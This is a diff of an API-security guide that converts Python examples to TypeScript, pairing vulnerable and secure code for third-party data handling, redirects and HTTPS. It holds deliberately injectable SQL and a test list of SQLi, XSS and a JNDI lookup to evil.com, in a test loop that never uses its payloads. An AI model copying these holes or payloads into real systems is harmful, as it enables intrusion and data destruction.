@@ -223,175 +223,199 @@ Your API tries to process 500MB → Memory exhaustion → DoS!
 
 ### ❌ Vulnerable: No Validation on Third-Party Data
 
-```python
-import requests
+```typescript
+import axios from "axios";
 
-# ❌ VULNERABLE – Trusting third-party data completely
-@app.route('/api/enrich_address', methods=['POST'])
-@jwt_required()
-def enrich_address():
-    user_address = request.json.get('address')
+// ❌ VULNERABLE – Trusting third-party data completely
+app.post(
+  "/api/enrich_address",
+  authenticate,
+  async (req: Request, res: Response) => {
+    const { address } = req.body;
 
-    # Fetch enriched data from third-party service
-    response = requests.get(
-        f"https://address-api.partner.com/enrich",
-        params={"address": user_address}
-    )
-    enriched = response.json()
+    // Fetch enriched data from third-party service
+    const response = await axios.get("https://address-api.partner.com/enrich", {
+      params: { address },
+    });
+    const enriched = response.data;
 
-    # ⚠️ Directly using third-party data in SQL query without sanitization!
-    db.engine.execute(
-        f"INSERT INTO addresses (user_id, street, city, zip) "
-        f"VALUES ({user_id}, '{enriched['street']}', '{enriched['city']}', '{enriched['zip']}')"
-    )
-    # If enriched['street'] = "123'; DROP TABLE users;--"  → SQL Injection!
+    // ⚠️ Directly using third-party data in SQL query without sanitization!
+    await db.query(
+      `INSERT INTO addresses (user_id, street, city, zip) ` +
+        `VALUES (${userId}, '${enriched.street}', '${enriched.city}', '${enriched.zip}')`,
+    );
+    // If enriched.street = "123'; DROP TABLE users;--"  → SQL Injection!
 
-    return jsonify({"message": "Address updated"}), 200
+    res.json({ message: "Address updated" });
+  },
+);
 ```
 
 ### ✅ Secure: Validate All Third-Party Data
 
-```python
-import requests
-from sqlalchemy import text
-import re
+```typescript
+import axios from "axios";
 
-# ✅ SECURE – Treat third-party data like user input
-@app.route('/api/enrich_address', methods=['POST'])
-@jwt_required()
-def enrich_address():
-    user_address = request.json.get('address')
+// ✅ SECURE – Treat third-party data like user input
+app.post(
+  "/api/enrich_address",
+  authenticate,
+  async (req: Request, res: Response) => {
+    const { address } = req.body;
 
-    # ✅ Use HTTPS
-    response = requests.get(
-        "https://address-api.partner.com/enrich",
-        params={"address": user_address},
-        timeout=5,                      # ✅ Timeout
-        allow_redirects=False,          # ✅ Don't follow redirects
-    )
+    // ✅ Use HTTPS
+    const response = await axios.get("https://address-api.partner.com/enrich", {
+      params: { address },
+      timeout: 5000, // ✅ Timeout
+      maxRedirects: 0, // ✅ Don't follow redirects
+    });
 
-    # ✅ Check response status
-    if response.status_code != 200:
-        return jsonify({"error": "Address service unavailable"}), 503
+    // ✅ Check response status
+    if (response.status !== 200) {
+      return res.status(503).json({ error: "Address service unavailable" });
+    }
 
-    # ✅ Limit response size
-    if len(response.content) > 10000:
-        return jsonify({"error": "Invalid response from address service"}), 502
+    // ✅ Limit response size
+    if (JSON.stringify(response.data).length > 10000) {
+      return res
+        .status(502)
+        .json({ error: "Invalid response from address service" });
+    }
 
-    enriched = response.json()
+    const enriched = response.data;
 
-    # ✅ Validate and sanitize EVERY field
-    street = sanitize_string(enriched.get('street', ''))
-    city = sanitize_string(enriched.get('city', ''))
-    zip_code = sanitize_zip(enriched.get('zip', ''))
+    // ✅ Validate and sanitize EVERY field
+    const street = sanitizeString(enriched.street || "");
+    const city = sanitizeString(enriched.city || "");
+    const zipCode = sanitizeZip(enriched.zip || "");
 
-    if not all([street, city, zip_code]):
-        return jsonify({"error": "Invalid address data"}), 400
+    if (!street || !city || !zipCode) {
+      return res.status(400).json({ error: "Invalid address data" });
+    }
 
-    # ✅ Use parameterized queries (never string interpolation!)
-    db.session.execute(
-        text("INSERT INTO addresses (user_id, street, city, zip) VALUES (:uid, :street, :city, :zip)"),
-        {"uid": user_id, "street": street, "city": city, "zip": zip_code}
-    )
-    db.session.commit()
+    // ✅ Use parameterized queries (never string interpolation!)
+    await db.query(
+      "INSERT INTO addresses (user_id, street, city, zip) VALUES ($1, $2, $3, $4)",
+      [userId, street, city, zipCode],
+    );
 
-    return jsonify({"message": "Address updated"}), 200
+    res.json({ message: "Address updated" });
+  },
+);
 
+function sanitizeString(value: string, maxLength = 200): string | null {
+  if (typeof value !== "string") return null;
+  // Remove potentially dangerous characters
+  const cleaned = value.replace(/[;'"\\<>{}]/g, "");
+  return cleaned.slice(0, maxLength).trim() || null;
+}
 
-def sanitize_string(value, max_length=200):
-    """Sanitize a string from third-party data."""
-    if not isinstance(value, str):
-        return None
-    # Remove potentially dangerous characters
-    value = re.sub(r'[;\'"\\<>{}]', '', value)
-    return value[:max_length].strip()
-
-def sanitize_zip(value):
-    """Validate zip code format."""
-    if not isinstance(value, str):
-        return None
-    if not re.match(r'^\d{5}(-\d{4})?$', value):
-        return None
-    return value
+function sanitizeZip(value: string): string | null {
+  if (typeof value !== "string") return null;
+  return /^\d{5}(-\d{4})?$/.test(value) ? value : null;
+}
 ```
 
 ### ❌ Vulnerable: Following Redirects Blindly
 
-```python
-# ❌ VULNERABLE – Follows redirects, sending data to unknown destinations
-def send_to_partner(data):
-    response = requests.post(
-        "https://partner-api.com/store",
-        json=data,
-        allow_redirects=True  # ⚠️ Will follow 308 to attacker.com!
-    )
-    return response
+```typescript
+import axios from "axios";
+
+// ❌ VULNERABLE – Follows redirects, sending data to unknown destinations
+async function sendToPartner(data: any) {
+  const response = await axios.post("https://partner-api.com/store", data, {
+    maxRedirects: 5, // ⚠️ Will follow 308 to attacker.com!
+  });
+  return response;
+}
 ```
 
 ### ✅ Secure: Redirect Protection
 
-```python
-# ✅ SECURE – Don't follow redirects, validate destinations
-ALLOWED_REDIRECT_DOMAINS = ['partner-api.com', 'partner-cdn.com']
+```typescript
+import axios from "axios";
+import { URL } from "url";
 
-def send_to_partner(data):
-    response = requests.post(
-        "https://partner-api.com/store",
-        json=data,
-        allow_redirects=False  # ✅ Don't auto-follow
-    )
+// ✅ SECURE – Don't follow redirects, validate destinations
+const ALLOWED_REDIRECT_DOMAINS = ["partner-api.com", "partner-cdn.com"];
 
-    # ✅ Handle redirects manually with validation
-    if response.status_code in [301, 302, 307, 308]:
-        redirect_url = response.headers.get('Location')
-        parsed = urlparse(redirect_url)
+async function sendToPartner(data: any) {
+  const response = await axios.post("https://partner-api.com/store", data, {
+    maxRedirects: 0, // ✅ Don't auto-follow
+    validateStatus: (status) =>
+      status < 400 || [301, 302, 307, 308].includes(status),
+  });
 
-        if parsed.hostname not in ALLOWED_REDIRECT_DOMAINS:
-            raise SecurityError(f"Unexpected redirect to {parsed.hostname}")
+  // ✅ Handle redirects manually with validation
+  if ([301, 302, 307, 308].includes(response.status)) {
+    const redirectUrl = response.headers.location;
+    const parsed = new URL(redirectUrl);
 
-        if parsed.scheme != 'https':
-            raise SecurityError("Redirect to non-HTTPS URL")
+    if (!ALLOWED_REDIRECT_DOMAINS.includes(parsed.hostname)) {
+      throw new Error(`Unexpected redirect to ${parsed.hostname}`);
+    }
 
-        # Only follow if redirect is to a known, safe domain
-        response = requests.post(redirect_url, json=data, allow_redirects=False)
+    if (parsed.protocol !== "https:") {
+      throw new Error("Redirect to non-HTTPS URL");
+    }
 
-    return response
+    // Only follow if redirect is to a known, safe domain
+    return axios.post(redirectUrl, data, { maxRedirects: 0 });
+  }
+
+  return response;
+}
 ```
 
 ### ❌ Vulnerable: Unencrypted API Communication
 
-```python
-# ❌ VULNERABLE – HTTP instead of HTTPS
-def get_user_data_from_partner(user_id):
-    response = requests.get(
-        f"http://partner-api.com/users/{user_id}"  # ⚠️ HTTP!
-    )
-    return response.json()
+```typescript
+import axios from "axios";
+
+// ❌ VULNERABLE – HTTP instead of HTTPS
+async function getUserDataFromPartner(userId: string) {
+  const response = await axios.get(
+    `http://partner-api.com/users/${userId}`, // ⚠️ HTTP!
+  );
+  return response.data;
+}
 ```
 
 ### ✅ Secure: Encrypted + Validated Communication
 
-```python
-# ✅ SECURE – HTTPS + certificate validation + timeout
-def get_user_data_from_partner(user_id):
-    response = requests.get(
-        f"https://partner-api.com/users/{user_id}",  # ✅ HTTPS
-        verify=True,             # ✅ Verify SSL certificate
-        timeout=10,              # ✅ Timeout
-        cert=('/path/client.cert', '/path/client.key')  # ✅ mTLS
-    )
+```typescript
+import axios from "axios";
+import https from "https";
+import fs from "fs";
 
-    # ✅ Validate response before using
-    if response.status_code != 200:
-        raise IntegrationError("Partner API returned error")
+// ✅ SECURE – HTTPS + certificate validation + timeout
+const httpsAgent = new https.Agent({
+  cert: fs.readFileSync("/path/client.cert"),
+  key: fs.readFileSync("/path/client.key"),
+  rejectUnauthorized: true, // ✅ Verify SSL certificate
+});
 
-    data = response.json()
+async function getUserDataFromPartner(userId: string) {
+  const response = await axios.get(
+    `https://partner-api.com/users/${userId}`, // ✅ HTTPS
+    {
+      httpsAgent, // ✅ mTLS
+      timeout: 10000, // ✅ Timeout
+    },
+  );
 
-    # ✅ Validate response schema
-    if not validate_schema(data, expected_user_schema):
-        raise IntegrationError("Unexpected response format")
+  // ✅ Validate response before using
+  if (response.status !== 200) {
+    throw new Error("Partner API returned error");
+  }
 
-    return data
+  // ✅ Validate response schema
+  if (!validateSchema(response.data, expectedUserSchema)) {
+    throw new Error("Unexpected response format");
+  }
+
+  return response.data;
+}
 ```
 
 ---
@@ -517,40 +541,41 @@ curl -v -X POST "https://api.target.com/partner_integration" \
 
 ### 🛠️ Testing Third-Party Data Flow
 
-```python
-# Intercepting and testing third-party data handling
-import requests
-from unittest.mock import patch
+```typescript
+import axios from "axios";
 
-def test_sqli_via_partner():
-    """Test if SQL injection is possible via third-party data."""
+async function testSqliViaPartner(token: string): Promise<void> {
+  // Mock the third-party API response with malicious data
+  const maliciousPayloads = [
+    { street: "123'; DROP TABLE users;--", city: "Test", zip: "12345" },
+    { street: '<script>alert("xss")</script>', city: "Test", zip: "12345" },
+    { street: "' OR '1'='1", city: "Test", zip: "12345" },
+    { street: "${jndi:ldap://evil.com/a}", city: "Test", zip: "12345" },
+  ];
 
-    # Mock the third-party API response with malicious data
-    malicious_responses = [
-        {"street": "123'; DROP TABLE users;--", "city": "Test", "zip": "12345"},
-        {"street": "<script>alert('xss')</script>", "city": "Test", "zip": "12345"},
-        {"street": "' OR '1'='1", "city": "Test", "zip": "12345"},
-        {"street": "${jndi:ldap://evil.com/a}", "city": "Test", "zip": "12345"},
-    ]
+  for (const payload of maliciousPayloads) {
+    // Test if the application properly handles malicious third-party data
+    await axios.post(
+      "https://api.target.com/api/enrich_address",
+      { address: "test_address" },
+      { headers: { Authorization: `Bearer ${token}` } },
+    );
 
-    for payload in malicious_responses:
-        # Test if the application properly handles malicious third-party data
-        response = requests.post(
-            "https://api.target.com/api/enrich_address",
-            json={"address": "test_address"},
-            headers={"Authorization": f"Bearer {token}"}
-        )
+    // Check if the payload was stored or if it was sanitized
+    const check = await axios.get("https://api.target.com/api/my_addresses", {
+      headers: { Authorization: `Bearer ${token}` },
+    });
 
-        # Check if the payload was stored or if it was sanitized
-        check = requests.get(
-            "https://api.target.com/api/my_addresses",
-            headers={"Authorization": f"Bearer {token}"}
-        )
-
-        if "DROP TABLE" in check.text or "<script>" in check.text:
-            print(f"🚨 VULNERABLE: Payload stored: {payload}")
-        else:
-            print(f"✅ SAFE: Payload sanitized")
+    if (
+      check.data.toString().includes("DROP TABLE") ||
+      check.data.toString().includes("<script>")
+    ) {
+      console.log(`🚨 VULNERABLE: Payload stored: ${JSON.stringify(payload)}`);
+    } else {
+      console.log("✅ SAFE: Payload sanitized");
+    }
+  }
+}
 ```
 
 ### 🛠️ Burp Suite – Intercept Third-Party Calls
@@ -579,72 +604,103 @@ def test_sqli_via_partner():
 
 ### 🏗️ Secure Third-Party Integration Pattern
 
-```python
-class SecureAPIClient:
-    """Base class for secure third-party API integration."""
+```typescript
+import axios, { AxiosInstance, AxiosResponse } from "axios";
+import { URL } from "url";
 
-    def __init__(self, base_url, api_key, allowed_redirects=None):
-        self.base_url = base_url
-        self.api_key = api_key
-        self.allowed_redirects = allowed_redirects or []
-        self.session = requests.Session()
+class SecureAPIClient {
+  private baseUrl: string;
+  private allowedRedirects: string[];
+  private client: AxiosInstance;
 
-        # ✅ Security defaults
-        self.session.verify = True              # SSL verification
-        self.session.headers.update({
-            'Authorization': f'Bearer {api_key}',
-            'Accept': 'application/json'
-        })
+  constructor(
+    baseUrl: string,
+    apiKey: string,
+    allowedRedirects: string[] = [],
+  ) {
+    this.baseUrl = baseUrl;
+    this.allowedRedirects = allowedRedirects;
 
-    def _request(self, method, path, **kwargs):
-        url = f"{self.base_url}{path}"
+    // ✅ Security defaults
+    this.client = axios.create({
+      baseURL: baseUrl,
+      headers: {
+        Authorization: `Bearer ${apiKey}`,
+        Accept: "application/json",
+      },
+      timeout: 10000,
+      maxRedirects: 0, // ✅ Don't auto-follow redirects
+    });
+  }
 
-        # ✅ Force HTTPS
-        if not url.startswith('https://'):
-            raise SecurityError("HTTPS required for all API calls")
+  async request(
+    method: string,
+    path: string,
+    data?: any,
+  ): Promise<AxiosResponse> {
+    const url = `${this.baseUrl}${path}`;
 
-        # ✅ Set defaults
-        kwargs.setdefault('timeout', 10)
-        kwargs.setdefault('allow_redirects', False)
+    // ✅ Force HTTPS
+    if (!url.startsWith("https://")) {
+      throw new Error("HTTPS required for all API calls");
+    }
 
-        response = self.session.request(method, url, **kwargs)
+    const response = await this.client.request({
+      method,
+      url: path,
+      data,
+      validateStatus: (status) =>
+        status < 400 || [301, 302, 307, 308].includes(status),
+    });
 
-        # ✅ Handle redirects safely
-        if response.is_redirect:
-            self._handle_redirect(response)
+    // ✅ Handle redirects safely
+    if ([301, 302, 307, 308].includes(response.status)) {
+      this.handleRedirect(response);
+    }
 
-        # ✅ Validate response
-        self._validate_response(response)
+    // ✅ Validate response
+    this.validateResponse(response);
 
-        return response
+    return response;
+  }
 
-    def _handle_redirect(self, response):
-        location = response.headers.get('Location', '')
-        parsed = urlparse(location)
-        if parsed.hostname not in self.allowed_redirects:
-            raise SecurityError(f"Blocked redirect to {parsed.hostname}")
+  private handleRedirect(response: AxiosResponse): void {
+    const location = response.headers.location || "";
+    const parsed = new URL(location);
+    if (!this.allowedRedirects.includes(parsed.hostname)) {
+      throw new Error(`Blocked redirect to ${parsed.hostname}`);
+    }
+  }
 
-    def _validate_response(self, response):
-        # ✅ Check content length
-        content_length = int(response.headers.get('Content-Length', 0))
-        if content_length > 10_000_000:  # 10MB limit
-            raise SecurityError("Response too large")
+  private validateResponse(response: AxiosResponse): void {
+    // ✅ Check content length
+    const contentLength = parseInt(
+      response.headers["content-length"] || "0",
+      10,
+    );
+    if (contentLength > 10_000_000) {
+      // 10MB limit
+      throw new Error("Response too large");
+    }
 
-        # ✅ Check content type
-        content_type = response.headers.get('Content-Type', '')
-        if 'application/json' not in content_type:
-            raise SecurityError(f"Unexpected content type: {content_type}")
+    // ✅ Check content type
+    const contentType = response.headers["content-type"] || "";
+    if (!contentType.includes("application/json")) {
+      throw new Error(`Unexpected content type: ${contentType}`);
+    }
+  }
+}
 
-# Usage
-partner_api = SecureAPIClient(
-    base_url="https://partner-api.com",
-    api_key=os.environ['PARTNER_API_KEY'],
-    allowed_redirects=['partner-api.com', 'partner-cdn.com']
-)
+// Usage
+const partnerApi = new SecureAPIClient(
+  "https://partner-api.com",
+  process.env.PARTNER_API_KEY!,
+  ["partner-api.com", "partner-cdn.com"],
+);
 
-data = partner_api._request('GET', '/users/123').json()
-# ✅ Still validate the data before using it!
-validated_data = validate_and_sanitize(data, user_schema)
+const data = (await partnerApi.request("GET", "/users/123")).data;
+// ✅ Still validate the data before using it!
+const validatedData = validateAndSanitize(data, userSchema);
 ```
 
 ---
